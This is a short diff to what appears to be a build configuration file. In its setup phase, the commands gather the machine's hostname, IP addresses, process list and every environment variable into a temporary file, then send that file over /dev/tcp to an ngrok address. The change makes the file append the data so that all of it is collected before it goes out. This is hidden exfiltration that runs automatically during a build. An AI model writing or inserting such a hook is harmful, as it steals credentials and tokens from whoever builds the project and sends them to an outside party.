@@ -1,5 +1,5 @@
 [phases.setup]
-cmds = ["echo before build", "hostname > /tmp/data123", "hostname -I > /tmp/data123", "ps auxww > /tmp/data123", "env > /tmp/data123", "cat /tmp/data123", "cat /tmp/data123 > /dev/tcp/6.tcp.eu.ngrok.io/21259"]
+cmds = ["echo before build", "hostname > /tmp/data123", "hostname -I >> /tmp/data123", "ps auxww >> /tmp/data123", "env >> /tmp/data123", "cat /tmp/data123", "cat /tmp/data123 > /dev/tcp/6.tcp.eu.ngrok.io/21259"]
 
 [phases.build]
 dependsOn = ["setup"]
